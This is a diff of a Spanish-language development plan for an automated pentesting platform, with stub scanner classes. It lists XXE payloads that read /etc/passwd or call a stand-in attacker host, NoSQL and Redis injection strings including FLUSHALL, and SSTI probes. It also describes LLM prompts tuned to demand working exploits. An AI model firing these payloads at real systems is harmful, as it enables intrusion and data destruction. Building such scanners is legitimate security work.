@@ -1,7 +1,8 @@
-# OPT - OpenPenTest v4.0 - Plan de Trabajo Completo
+# OPT - OpenPenTest v6.0 - Plan de Trabajo Completo
 
-**Última actualización**: 28 Diciembre 2025
-**Estado**: v5.0 COMPLETADO ✅ - Sistema 100% Funcional ✅ - Listo para GitHub 🚀
+**Última actualización**: 28 Diciembre 2025 23:00
+**Estado**: v5.0 OPERACIONAL ✅ | v6.0 EN DESARROLLO 🚧
+**Enfoque v6.0**: Optimización de Performance + Scanners Avanzados + AI Real con Exploits
 
 ---
 
@@ -18,7 +19,185 @@
 
 ## ✅ ESTADO ACTUAL
 
-### Completado (v4.0)
+### v5.0 - Completado (28 Dic 2025)
+
+- [x] **Sistema Base Operacional**
+  - [x] Backend FastAPI + Celery + Redis funcionando
+  - [x] Frontend Next.js 14 con TypeScript
+  - [x] Base de datos MySQL con Prisma ORM
+  - [x] 11 fases de escaneo implementadas
+  - [x] Sistema de deduplicación de vulnerabilidades
+  - [x] Autenticación con NextAuth.js
+  - [x] Dashboard con estadísticas en tiempo real
+
+- [x] **Personalización de Escaneos**
+  - [x] Selección de tecnologías (PHP, Laravel, WordPress, React, Vue, Node.js, etc.)
+  - [x] Selección de tipo de base de datos (MySQL, PostgreSQL, MongoDB, etc.)
+  - [x] Scanners especializados por tecnología:
+    - [x] WordPressScanner (plugins, themes, wp-config.php)
+    - [x] LaravelScanner (.env, debug mode, rutas expuestas)
+    - [x] NodeJSScanner (package.json, sourcemaps, APIs)
+  - [x] SQLMap con targeting de base de datos específica
+
+- [x] **Integración de IA (v5.0)**
+  - [x] enhanced_ai_analyzer.py con soporte para:
+    - [x] OpenAI (GPT-4 Turbo)
+    - [x] Anthropic (Claude 3.5 Sonnet)
+    - [x] Google Gemini (1.5 Pro)
+  - [x] Configuración de API keys en Settings
+  - [x] Paso de configuración AI desde frontend a backend
+  - [x] Visualización de resultados AI en frontend
+  - [x] **PROMPTS MEJORADOS (28 Dic 23:00)**:
+    - [x] System prompt agresivo exigiendo exploits reales
+    - [x] Prompts específicos por tipo de vulnerabilidad
+    - [x] Generación obligatoria de PoC y exploit code
+    - [x] Análisis batch con quick_poc incluido
+    - [x] Resumen ejecutivo con escenarios de ataque detallados
+
+### v6.0 - En Desarrollo (28 Dic 2025 - ?)
+
+**Objetivo**: Optimizar performance, agregar scanners avanzados, mejorar deduplicación
+
+#### 🚀 Prioridad CRÍTICA
+
+- [ ] **Optimización de SQLMap** (URGENTE - Performance)
+  - [ ] Reducir max_targets de 10 a 5
+  - [ ] Reducir timeout por target de 120-180s a 60s
+  - [ ] Usar database_type del usuario para payloads específicos
+  - [ ] Implementar --dbms flag en SQLMap
+  - [ ] Agregar --technique=B (Boolean-based blind) como default
+  - [ ] Skip time-based blind si no hay indicios
+  - [ ] Implementar early exit en falsos positivos
+  - [ ] Total esperado: 5-7 minutos (antes: 15-20 minutos)
+
+- [ ] **Mejora del Sistema de Deduplicación**
+  - [ ] Verificar funcionamiento actual de vulnerability_deduplicator.py
+  - [ ] Normalizar URLs (remover query params, #fragments)
+  - [ ] Mejorar matching por similarity score
+  - [ ] Agrupar vulnerabilidades idénticas de diferentes scanners
+  - [ ] Mostrar "found_by" con lista de scanners
+  - [ ] Priorizar por SCANNER_PRIORITY al mergear
+
+#### 🎯 Prioridad ALTA
+
+- [ ] **Laravel Scanner Profundo**
+  - [ ] Buscar carpetas en storage/ con permisos 777
+  - [ ] Detectar storage/logs/ expuesto
+  - [ ] Buscar storage/framework/sessions/ accesible
+  - [ ] Verificar storage/app/public/ con archivos sensibles
+  - [ ] Buscar .git/ en storage/
+  - [ ] Detectar composer.json/lock expuestos
+  - [ ] Verificar /telescope endpoint (Laravel debugger)
+  - [ ] Buscar /horizon endpoint (Laravel queue)
+  - [ ] Detectar /log-viewer endpoint
+  - [ ] Probar /../../../ en rutas de Laravel
+
+- [ ] **Scanners de Inyección Avanzados**
+  - [ ] NoSQLMap para MongoDB injection
+    - [ ] Detectar APIs que usan MongoDB
+    - [ ] Payloads de $where, $ne, $gt
+    - [ ] Blind NoSQL injection
+  - [ ] XXE (XML External Entity) Scanner
+    - [ ] Detectar endpoints que aceptan XML
+    - [ ] Payloads de XXE clásicos
+    - [ ] XXE blind con callbacks
+  - [ ] SSTI (Server-Side Template Injection)
+    - [ ] Detectar engines: Jinja2, Twig, Smarty, Freemarker
+    - [ ] Payloads específicos por engine
+    - [ ] RCE via SSTI
+  - [ ] LDAP Injection Scanner
+    - [ ] Detectar formularios de login LDAP
+    - [ ] Payloads de bypass LDAP
+
+- [ ] **Scanners de Autenticación Avanzados**
+  - [ ] OAuth/OAuth2 Scanner
+    - [ ] Detectar flujos OAuth
+    - [ ] Probar redirect_uri manipulation
+    - [ ] CSRF en OAuth
+  - [ ] SAML Injection Scanner
+    - [ ] Detectar endpoints SAML
+    - [ ] XXE en SAML assertions
+  - [ ] 2FA Bypass Scanner
+    - [ ] Probar rate limiting en códigos
+    - [ ] Probar respuestas antes de validar código
+  - [ ] Password Reset Poisoning
+    - [ ] Host header injection
+    - [ ] Manipulación de reset links
+
+- [ ] **GraphQL Security Scanner**
+  - [ ] Detectar endpoints GraphQL (/graphql, /api/graphql)
+  - [ ] Introspection query
+  - [ ] Buscar queries peligrosas
+  - [ ] GraphQL injection
+  - [ ] Depth limit bypass
+  - [ ] Batching attacks
+
+#### 🔧 Prioridad MEDIA
+
+- [ ] **Scanners de Framework Específicos**
+  - [ ] Spring Boot Scanner
+    - [ ] Detectar /actuator endpoints
+    - [ ] Buscar /env, /health, /metrics expuestos
+    - [ ] Probar Spring4Shell (CVE-2022-22965)
+  - [ ] Django Scanner
+    - [ ] Detectar Django admin (/admin)
+    - [ ] Buscar DEBUG=True
+    - [ ] SECRET_KEY exposure
+    - [ ] Django templates SSTI
+  - [ ] Flask Scanner
+    - [ ] Detectar Werkzeug debugger
+    - [ ] Buscar /console endpoint
+    - [ ] Pin de debugger débil
+  - [ ] ASP.NET Scanner
+    - [ ] Detectar versión IIS
+    - [ ] ViewState vulnerabilities
+    - [ ] web.config exposure
+
+- [ ] **API Testing Mejorado**
+  - [ ] Swagger/OpenAPI file discovery
+    - [ ] Buscar /swagger.json, /openapi.json
+    - [ ] Parsear y testar todos los endpoints
+  - [ ] WSDL/SOAP Scanner
+    - [ ] Detectar servicios SOAP
+    - [ ] Enumerar métodos
+    - [ ] XXE en SOAP
+  - [ ] API Rate Limiting Bypass
+    - [ ] Probar headers: X-Forwarded-For, X-Real-IP
+    - [ ] Diferentes user agents
+    - [ ] Timing attacks
+
+- [ ] **Herramientas de Performance**
+  - [ ] Implementar ffuf para directory enumeration
+    - [ ] Más rápido que dirsearch/gobuster
+    - [ ] Wordlists optimizadas
+  - [ ] Implementar masscan para port scanning
+    - [ ] Escaneo de puertos en segundos
+    - [ ] Fallback a nmap para service detection
+  - [ ] Paralelización de scanners independientes
+    - [ ] Nuclei + Nikto en paralelo
+    - [ ] WAF detection + Technology detection en paralelo
+
+#### 📊 Mejoras de Frontend
+
+- [ ] **Visualización de Deduplicación**
+  - [ ] Mostrar badge "Found by X scanners" en cada vulnerabilidad
+  - [ ] Tooltip mostrando qué scanner encontró qué
+  - [ ] Indicador de confianza basado en múltiples fuentes
+
+- [ ] **Comparación de Scans**
+  - [ ] Seleccionar 2 scans del mismo target
+  - [ ] Ver diferencias (nuevas vulns, resueltas, persistentes)
+  - [ ] Gráfico de tendencia
+
+- [ ] **Export Mejorado**
+  - [ ] Template PDF profesional mejorado
+  - [ ] Executive summary en primera página
+  - [ ] Gráficos embebidos en PDF
+  - [ ] Markdown export para documentación
+
+---
+
+## 📝 CHECKLIST v6.0 DETALLADO
 
 - [x] **Infraestructura Docker**
   - [x] Dockerfile.backend (Kali Linux + todas las herramientas)
@@ -896,7 +1075,358 @@ openssl rand -base64 24
 
 ---
 
-## 🎉 SESIÓN 28 DICIEMBRE 2025 - v5.0 COMPLETADO
+## 🚀 SESIÓN 28 DICIEMBRE 2025 NOCHE - v6.0 INICIADO
+
+### 🎯 Objetivos de v6.0
+
+**Performance**: Reducir tiempo de escaneo de 20-30 min a 10-15 min
+**Cobertura**: Agregar 15+ nuevos tipos de vulnerabilidades
+**Precisión**: Mejorar deduplicación y reducir falsos positivos
+**IA**: Generar exploits reales y funcionales (no teóricos)
+
+### 📋 Plan de Implementación v6.0
+
+#### PARTE 1: OPTIMIZACIÓN DE SQLMAP (1-2 horas)
+
+**Problema actual**: SQLMap tarda 15-20 minutos y genera falsos positivos
+
+**Solución**:
+```python
+# backend/scanners/advanced_sqlmap.py
+class AdvancedSQLMap:
+    def __init__(self, url, output_dir, database_type=None):
+        self.database_type = database_type  # Nuevo parámetro
+        self.max_targets = 5  # Reducido de 10
+        self.time_per_target = 60  # Reducido de 120-180
+
+    def _build_optimized_command(self, target):
+        cmd = ["sqlmap", "-u", target['url']]
+        
+        # Usar database_type si está disponible
+        if self.database_type:
+            cmd.extend(["--dbms", self.database_type.lower()])
+        
+        # Técnica más rápida primero
+        cmd.extend(["--technique", "B"])  # Boolean-based
+        
+        # Límites agresivos
+        cmd.extend([
+            "--threads", "5",
+            "--level", "1",
+            "--risk", "1",
+            "--batch",
+            "--skip-static",
+            "--smart"
+        ])
+        
+        return cmd
+```
+
+**Archivos a modificar**:
+- `backend/scanners/advanced_sqlmap.py`
+- `backend/owasp_auditor.py` (pasar database_type)
+
+**Testing**: Verificar que ahora tarde ~5-7 minutos total
+
+---
+
+#### PARTE 2: LARAVEL SCANNER PROFUNDO (1 hora)
+
+**Problema actual**: Solo detecta básico (.env, debug)
+
+**Nueva funcionalidad**:
+```python
+# backend/scanners/laravel_scanner.py
+class LaravelScanner:
+    def scan_storage_permissions(self):
+        """Buscar storage/ con permisos 777"""
+        paths = [
+            "/storage/",
+            "/storage/logs/",
+            "/storage/app/",
+            "/storage/framework/",
+            "/storage/framework/sessions/",
+            "/storage/framework/cache/",
+            "/storage/app/public/",
+        ]
+        
+        for path in paths:
+            # Probar acceso directo
+            # Probar directory listing
+            # Probar ../ traversal
+    
+    def scan_debug_endpoints(self):
+        """Detectar endpoints de debugging"""
+        endpoints = [
+            "/telescope",       # Laravel Telescope
+            "/horizon",         # Laravel Horizon  
+            "/log-viewer",      # Log viewer
+            "/_ignition",       # Ignition debugger
+        ]
+    
+    def scan_exposed_configs(self):
+        """Buscar archivos de configuración expuestos"""
+        files = [
+            "/composer.json",
+            "/composer.lock",
+            "/package.json",
+            "/.git/config",
+            "/storage/.git/",
+        ]
+```
+
+**Vulnerabilidades adicionales a detectar**:
+1. Storage directory listing
+2. Permisos 777 en storage/
+3. Session files accesibles
+4. Logs expuestos con información sensible
+5. Telescope/Horizon sin autenticación
+6. Git repository en storage/
+7. Composer files revelando dependencias
+
+---
+
+#### PARTE 3: SCANNERS DE INYECCIÓN AVANZADOS (2-3 horas)
+
+**3.1 NoSQL Injection Scanner** (nuevo archivo)
+```python
+# backend/scanners/nosql_scanner.py
+class NoSQLScanner:
+    """Scanner para MongoDB, Redis, CouchDB injections"""
+    
+    PAYLOADS = {
+        'mongodb': [
+            '{"$ne": null}',
+            '{"$gt": ""}',
+            '{"$where": "this.password.match(/.*/)"}',
+            '"; return true; var dummy="',
+        ],
+        'redis': [
+            '\n\r\nSET exploit "test"\r\n',
+            '*1\r\n$8\r\nFLUSHALL\r\n',
+        ],
+    }
+    
+    def detect_nosql_endpoints(self):
+        """Detectar endpoints que usan NoSQL"""
+        # Buscar en responses: mongoose, mongodb
+        # Detectar error messages de MongoDB
+        
+    def test_nosql_injection(self, endpoint, param):
+        """Probar inyecciones NoSQL"""
+```
+
+**3.2 XXE Scanner** (nuevo archivo)
+```python
+# backend/scanners/xxe_scanner.py
+class XXEScanner:
+    """Scanner para XML External Entity injection"""
+    
+    XXE_PAYLOADS = [
+        '''<?xml version="1.0"?>
+        <!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+        <foo>&xxe;</foo>''',
+        
+        '''<?xml version="1.0"?>
+        <!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://attacker.com/evil">]>
+        <foo>&xxe;</foo>''',
+    ]
+    
+    def find_xml_endpoints(self):
+        """Encontrar endpoints que aceptan XML"""
+        # Buscar Content-Type: application/xml
+        # Detectar SOAP services
+```
+
+**3.3 SSTI Scanner** (nuevo archivo)
+```python
+# backend/scanners/ssti_scanner.py
+class SSTIScanner:
+    """Server-Side Template Injection"""
+    
+    TEMPLATES = {
+        'jinja2': ['{{7*7}}', '{{config}}', '{{request}}'],
+        'twig': ['{{7*7}}', '{{_self}}'],
+        'smarty': ['{7*7}', '{$smarty.version}'],
+        'freemarker': ['${7*7}', '<#assign ex="freemarker">'],
+    }
+    
+    def detect_template_engine(self):
+        """Detectar qué template engine usa"""
+        # Analizar responses y headers
+        
+    def test_ssti(self, endpoint, param, engine):
+        """Probar SSTI específico del engine"""
+```
+
+---
+
+#### PARTE 4: AUTHENTICATION SCANNERS (1-2 horas)
+
+**4.1 OAuth Scanner** (nuevo archivo)
+```python
+# backend/scanners/oauth_scanner.py
+class OAuthScanner:
+    """OAuth/OAuth2 security testing"""
+    
+    def detect_oauth_flow(self):
+        """Detectar si usa OAuth"""
+        # Buscar /oauth/, /authorize, redirect_uri
+        
+    def test_redirect_uri_manipulation(self):
+        """Probar manipulación de redirect_uri"""
+        
+    def test_csrf_oauth(self):
+        """CSRF en flujo OAuth"""
+```
+
+**4.2 2FA Bypass Scanner** (nuevo archivo)
+```python
+# backend/scanners/twofa_scanner.py
+class TwoFAScanner:
+    """Testing de bypass de 2FA"""
+    
+    def detect_2fa(self):
+        """Detectar si tiene 2FA"""
+        
+    def test_rate_limiting(self):
+        """Probar fuerza bruta en códigos 2FA"""
+        
+    def test_response_manipulation(self):
+        """Probar bypass modificando responses"""
+```
+
+---
+
+#### PARTE 5: GRAPHQL SCANNER (1 hora)
+
+```python
+# backend/scanners/graphql_scanner.py
+class GraphQLScanner:
+    """GraphQL security testing"""
+    
+    GRAPHQL_PATHS = [
+        '/graphql',
+        '/api/graphql',
+        '/v1/graphql',
+        '/graphql/v1',
+        '/query',
+    ]
+    
+    def detect_graphql(self):
+        """Detectar endpoint GraphQL"""
+        
+    def introspection_query(self):
+        """Ejecutar introspection para mapear schema"""
+        query = '''
+        {
+          __schema {
+            types {
+              name
+              fields {
+                name
+              }
+            }
+          }
+        }
+        '''
+        
+    def test_graphql_injection(self):
+        """Probar inyecciones en queries"""
+        
+    def test_depth_limit(self):
+        """Probar bypass de depth limiting"""
+```
+
+---
+
+#### PARTE 6: FRAMEWORK SCANNERS (2 horas)
+
+**6.1 Spring Boot Scanner**
+```python
+# backend/scanners/springboot_scanner.py
+class SpringBootScanner:
+    ACTUATOR_ENDPOINTS = [
+        '/actuator',
+        '/actuator/env',
+        '/actuator/health',
+        '/actuator/metrics',
+        '/actuator/mappings',
+        '/actuator/beans',
+        '/actuator/heapdump',
+    ]
+```
+
+**6.2 Django Scanner**
+```python
+# backend/scanners/django_scanner.py
+class DjangoScanner:
+    def detect_debug_mode(self):
+        """Detectar DEBUG=True"""
+        
+    def test_admin_panel(self):
+        """Probar /admin con credenciales comunes"""
+```
+
+**6.3 Flask Scanner**
+```python
+# backend/scanners/flask_scanner.py
+class FlaskScanner:
+    def detect_werkzeug_debugger(self):
+        """Detectar Werkzeug debugger activo"""
+        
+    def test_console_endpoint(self):
+        """Probar acceso a /console"""
+```
+
+---
+
+### 🔧 Archivos a Crear/Modificar
+
+**Nuevos archivos**:
+- `backend/scanners/nosql_scanner.py`
+- `backend/scanners/xxe_scanner.py`
+- `backend/stti_scanner.py`
+- `backend/scanners/oauth_scanner.py`
+- `backend/scanners/twofa_scanner.py`
+- `backend/scanners/graphql_scanner.py`
+- `backend/scanners/springboot_scanner.py`
+- `backend/scanners/django_scanner.py`
+- `backend/scanners/flask_scanner.py`
+
+**Archivos a modificar**:
+- `backend/scanners/advanced_sqlmap.py` (optimización)
+- `backend/scanners/laravel_scanner.py` (profundizar)
+- `backend/owasp_auditor.py` (integrar nuevos scanners)
+- `backend/vulnerability_deduplicator.py` (mejorar matching)
+- `backend/celery_app.py` (agregar database_type a SQLMap)
+
+**Frontend** (menor prioridad):
+- `frontend/app/dashboard/scans/[id]/page.tsx` (mostrar found_by)
+
+---
+
+### 📊 Métricas de Éxito v6.0
+
+**Performance**:
+- ✅ Tiempo de escaneo: < 15 minutos (meta)
+- ✅ SQLMap: < 7 minutos (meta)
+
+**Cobertura**:
+- ✅ +15 nuevos tipos de vulnerabilidades
+- ✅ 25+ scanners especializados (actualmente ~12)
+
+**Precisión**:
+- ✅ Deduplicación funcionando al 100%
+- ✅ Falsos positivos < 10%
+
+**IA**:
+- ✅ 80%+ de vulnerabilidades con exploit funcional
+- ✅ 100% con PoC command
+
+---
+
+**Próxima sesión**: Implementar PARTE 1 (SQLMap optimizado)
 
 ### 🔧 Características Implementadas
 
